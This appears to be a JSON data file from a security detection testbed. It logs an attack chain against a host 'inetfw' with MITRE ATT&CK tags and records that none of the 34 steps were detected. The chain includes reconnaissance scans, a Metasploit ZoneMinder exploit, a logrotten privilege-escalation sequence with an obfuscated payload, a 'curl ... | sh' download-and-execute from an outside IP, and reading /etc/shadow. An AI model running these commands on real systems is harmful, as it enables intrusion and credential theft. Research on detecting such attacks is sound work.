@@ -1,0 +1,328 @@
+{
+ "scenario": "scenario_1_racecondition_sshkey",
+ "victim": "inetfw",
+ "n_events": 5,
+ "files": [
+  {
+   "file": "/tmp/s8/data/scenario_1_racecondition_sshkey/scenario_1_racecondition_sshkey/inetfw/logs/log/auth.log",
+   "kind": "auth",
+   "events": 5
+  }
+ ],
+ "steps": [
+  {
+   "ts": "2025-12-09T17:26:09+00:00",
+   "kind": "Shell-Command",
+   "cmd": "dnsenum -f /usr/local/share/SecLists/Discovery/DNS/subdomains-top1million-5000.txt --dnsserver 192.42.0.233 attackbed.co",
+   "tech": "T1590.002,T1591",
+   "tactic": "Reconnaissance",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:26:28+00:00",
+   "kind": "Shell-Command",
+   "cmd": "sudo nmap -O -sT --top-ports 100 video.attackbed.com",
+   "tech": "T1595,T1592.002",
+   "tactic": "Reconnaissance",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:26:56+00:00",
+   "kind": "Shell-Command",
+   "cmd": "nikto -host video.attackbed.com",
+   "tech": "T1595.002",
+   "tactic": "Reconnaissance",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:27:58+00:00",
+   "kind": "Shell-Command",
+   "cmd": "ffuf -w /usr/local/share/SecLists/Discovery/Web-Content/raft-small-directories-lowercase.txt -u http://video.attackbed.c",
+   "tech": "T1595.003",
+   "tactic": "Reconnaissance",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:29:48+00:00",
+   "kind": "Msf-Module",
+   "cmd": "exploit/unix/webapp/zoneminder_snapshots",
+   "tech": "T1190,T1059.006",
+   "tactic": "Initial Access",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:31:11+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "upload /var/www/html/logrotten",
+   "tech": "T1105",
+   "tactic": "Command and Control",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:31:27+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "upload /var/www/html/linpeas.sh",
+   "tech": "T1105",
+   "tactic": "Command and Control",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:32:00+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "python3 -c \"import pty;pty.spawn(\\\"/bin/bash\\\")\";",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:32:16+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export SHELL=bash",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:32:33+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export TERM=xterm256-color",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:32:49+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "stty rows 38 columns 116",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:33:05+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export PS1=\"PWN >\"",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:33:22+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "chmod +x logrotten",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:33:38+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "chmod +x linpeas.sh",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:33:54+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "./linpeas.sh -s -q -N 2> /dev/null",
+   "tech": "T1087,T1083,T1201,T1069,T1057,T1518,T1082,T1614,T1016,T1049,T1033,T1007,T1615",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:44:11+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "id",
+   "tech": "T1033",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:44:26+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "cd /var/www/default",
+   "tech": "T1546",
+   "tactic": "Privilege Escalation,Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:44:42+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "echo \"if [ \\`id -u\\` -eq 0 ]; then \\$( echo exec\\(__import__\\(\\'zlib\\'\\).decompress\\(__import__\\(\\'base64\\'\\).b64decode\\",
+   "tech": "T1546",
+   "tactic": "Privilege Escalation,Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:44:58+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "rm -rf log",
+   "tech": "T1546",
+   "tactic": "Privilege Escalation,Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:45:15+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "mkdir log",
+   "tech": "T1546",
+   "tactic": "Privilege Escalation,Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:45:31+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "echo empty > log/accesss.log",
+   "tech": "T1546",
+   "tactic": "Privilege Escalation,Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T17:45:47+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "/tmp/logrotten -p /var/www/default/payload /var/www/default/log/accesss.log",
+   "tech": "T1546",
+   "tactic": "Privilege Escalation,Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:13:17+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "python3 -c \"import pty;pty.spawn(\\\"/bin/bash\\\")\";",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:13:34+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export SHELL=bash",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:13:50+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export TERM=xterm256-color",
+   "tech": "T1059",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:14:23+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "id",
+   "tech": "T1033",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:14:39+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "curl http://192.42.1.174/README.txt.1 | sh",
+   "tech": "T1105",
+   "tactic": "",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:15:35+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "id",
+   "tech": "T1033",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:16:53+00:00",
+   "kind": "SSH-Command",
+   "cmd": "id",
+   "tech": "T1033",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:17:24+00:00",
+   "kind": "SSH-Command",
+   "cmd": "cat /etc/shadow",
+   "tech": "T1003.008",
+   "tactic": "Credential Access",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:17:39+00:00",
+   "kind": "SSH-Command",
+   "cmd": "lspci",
+   "tech": "T1120",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:17:54+00:00",
+   "kind": "SSH-Command",
+   "cmd": "command -v lsusb",
+   "tech": "T1120",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:18:09+00:00",
+   "kind": "SSH-Command",
+   "cmd": "date",
+   "tech": "T1124",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-09T18:18:24+00:00",
+   "kind": "SSH-Command",
+   "cmd": "find /usr -name \\*virtualbox\\*",
+   "tech": "T1497.001",
+   "tactic": "Defense Evasion, Discovery",
+   "rules": [],
+   "visible": false
+  }
+ ],
+ "flag_before_attack": 0,
+ "flag_before_attack_rules": [],
+ "summary": {
+  "steps": 34,
+  "detected": 0,
+  "visible": 0,
+  "visible_detected": 0
+ }
+}
